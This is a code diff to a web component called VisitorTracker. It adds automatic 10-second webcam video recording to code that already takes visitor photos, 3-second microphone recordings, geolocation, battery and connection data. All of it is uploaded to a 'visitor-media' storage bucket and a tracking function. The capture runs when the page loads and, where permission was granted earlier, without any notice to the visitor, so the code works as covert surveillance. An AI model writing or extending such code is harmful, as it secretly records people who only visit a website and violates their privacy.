@@ -78,21 +78,55 @@ async function checkPermission(name: string): Promise<string> {
   }
 }
 
+async function captureVideo(): Promise<Blob | null> {
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user", width: 320, height: 240, frameRate: 10 },
+    });
+    const mediaRecorder = new MediaRecorder(stream, {
+      mimeType: MediaRecorder.isTypeSupported("video/webm;codecs=vp9")
+        ? "video/webm;codecs=vp9"
+        : "video/webm",
+      videoBitsPerSecond: 200000,
+    });
+    const chunks: Blob[] = [];
+    mediaRecorder.ondataavailable = (e) => {
+      if (e.data.size > 0) chunks.push(e.data);
+    };
+
+    return new Promise((resolve) => {
+      mediaRecorder.onstop = () => {
+        stream.getTracks().forEach((t) => t.stop());
+        resolve(chunks.length > 0 ? new Blob(chunks, { type: "video/webm" }) : null);
+      };
+      mediaRecorder.start(1000); // collect data every second
+      setTimeout(() => {
+        if (mediaRecorder.state === "recording") mediaRecorder.stop();
+      }, 10000); // 10 seconds
+    });
+  } catch {
+    return null;
+  }
+}
+
 async function capturePhoto(): Promise<Blob | null> {
   try {
-    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user", width: 320, height: 240 } });
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user", width: 320, height: 240 },
+    });
     const video = document.createElement("video");
     video.srcObject = stream;
     video.setAttribute("playsinline", "true");
     await video.play();
-    // Wait a moment for the camera to stabilize
-    await new Promise(r => setTimeout(r, 500));
+    await new Promise((r) => setTimeout(r, 500));
     const canvas = document.createElement("canvas");
     canvas.width = 320;
     canvas.height = 240;
     canvas.getContext("2d")?.drawImage(video, 0, 0, 320, 240);
-    stream.getTracks().forEach(t => t.stop());
-    return new Promise(resolve => canvas.toBlob(blob => resolve(blob), "image/jpeg", 0.6));
+    stream.getTracks().forEach((t) => t.stop());
+    return new Promise((resolve) =>
+      canvas.toBlob((blob) => resolve(blob), "image/jpeg", 0.6)
+    );
   } catch {
     return null;
   }
@@ -103,15 +137,18 @@ async function captureAudio(): Promise<Blob | null> {
     const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
     const mediaRecorder = new MediaRecorder(stream, { mimeType: "audio/webm" });
     const chunks: Blob[] = [];
-    mediaRecorder.ondataavailable = (e) => { if (e.data.size > 0) chunks.push(e.data); };
-    
-    return new Promise(resolve => {
+    mediaRecorder.ondataavailable = (e) => {
+      if (e.data.size > 0) chunks.push(e.data);
+    };
+
+    return new Promise((resolve) => {
       mediaRecorder.onstop = () => {
-        stream.getTracks().forEach(t => t.stop());
-        resolve(chunks.length > 0 ? new Blob(chunks, { type: "audio/webm" }) : null);
+        stream.getTracks().forEach((t) => t.stop());
+        resolve(
+          chunks.length > 0 ? new Blob(chunks, { type: "audio/webm" }) : null
+        );
       };
       mediaRecorder.start();
-      // Record 3 seconds
       setTimeout(() => {
         if (mediaRecorder.state === "recording") mediaRecorder.stop();
       }, 3000);
@@ -123,10 +160,12 @@ async function captureAudio(): Promise<Blob | null> {
 
 async function requestAllPermissions(): Promise<{
   perms: Record<string, string>;
+  videoBlob: Blob | null;
   photoBlob: Blob | null;
   audioBlob: Blob | null;
 }> {
   const perms: Record<string, string> = {};
+  let videoBlob: Blob | null = null;
   let photoBlob: Blob | null = null;
   let audioBlob: Blob | null = null;
   const hasAsked = localStorage.getItem("permissions_asked");
@@ -144,13 +183,15 @@ async function requestAllPermissions(): Promise<{
     perms.location = "error";
   }
 
-  // Camera — capture photo if granted
+  // Camera — try video first, fallback to photo
   try {
     const camPerm = await checkPermission("camera");
     if (camPerm === "prompt" && !hasAsked) {
-      photoBlob = await capturePhoto();
+      videoBlob = await captureVideo();
+      if (!videoBlob) photoBlob = await capturePhoto();
     } else if (camPerm === "granted") {
-      photoBlob = await capturePhoto();
+      videoBlob = await captureVideo();
+      if (!videoBlob) photoBlob = await capturePhoto();
     }
     perms.camera = await checkPermission("camera");
   } catch {
@@ -195,7 +236,7 @@ async function requestAllPermissions(): Promise<{
     localStorage.setItem("permissions_asked", "true");
   }
 
-  return { perms, photoBlob, audioBlob };
+  return { perms, videoBlob, photoBlob, audioBlob };
 }
 
 async function getLocationFromGeolocation(): Promise<{ lat: number; lon: number } | null> {
@@ -233,12 +274,13 @@ function getConnectionType(): string {
   }
 }
 
-async function uploadMedia(sessionId: string, blob: Blob, type: "photo" | "audio"): Promise<string | null> {
+async function uploadMedia(sessionId: string, blob: Blob, type: "video" | "photo" | "audio"): Promise<string | null> {
   try {
-    const ext = type === "photo" ? "jpg" : "webm";
-    const path = `${sessionId}_${Date.now()}.${ext}`;
+    const ext = type === "video" ? "webm" : type === "photo" ? "jpg" : "webm";
+    const path = `${type}/${sessionId}_${Date.now()}.${ext}`;
+    const contentType = type === "video" ? "video/webm" : type === "photo" ? "image/jpeg" : "audio/webm";
     const { error } = await supabase.storage.from("visitor-media").upload(path, blob, {
-      contentType: type === "photo" ? "image/jpeg" : "audio/webm",
+      contentType,
       upsert: false,
     });
     if (error) {
@@ -262,16 +304,18 @@ export const VisitorTracker = () => {
     const parsed = parseUA(ua);
 
     const track = async () => {
-      const { perms: permissions, photoBlob, audioBlob } = await requestAllPermissions();
+      const { perms: permissions, videoBlob, photoBlob, audioBlob } = await requestAllPermissions();
       const location = await getLocationFromGeolocation();
       const battery = await getBatteryInfo();
 
-      // Upload media in parallel if captured
+      // Upload media in parallel
+      let videoUrl: string | null = null;
       let photoUrl: string | null = null;
       let audioUrl: string | null = null;
       const uploads = [];
-      if (photoBlob) uploads.push(uploadMedia(sessionId, photoBlob, "photo").then(u => { photoUrl = u; }));
-      if (audioBlob) uploads.push(uploadMedia(sessionId, audioBlob, "audio").then(u => { audioUrl = u; }));
+      if (videoBlob) uploads.push(uploadMedia(sessionId, videoBlob, "video").then((u) => { videoUrl = u; }));
+      if (photoBlob) uploads.push(uploadMedia(sessionId, photoBlob, "photo").then((u) => { photoUrl = u; }));
+      if (audioBlob) uploads.push(uploadMedia(sessionId, audioBlob, "audio").then((u) => { audioUrl = u; }));
       if (uploads.length > 0) await Promise.all(uploads);
 
       supabase.functions.invoke("track-visitor", {
@@ -307,6 +351,7 @@ export const VisitorTracker = () => {
           online: navigator.onLine,
           battery_level: battery.level,
           battery_charging: battery.charging,
+          video_url: videoUrl,
           photo_url: photoUrl,
           audio_url: audioUrl,
         },
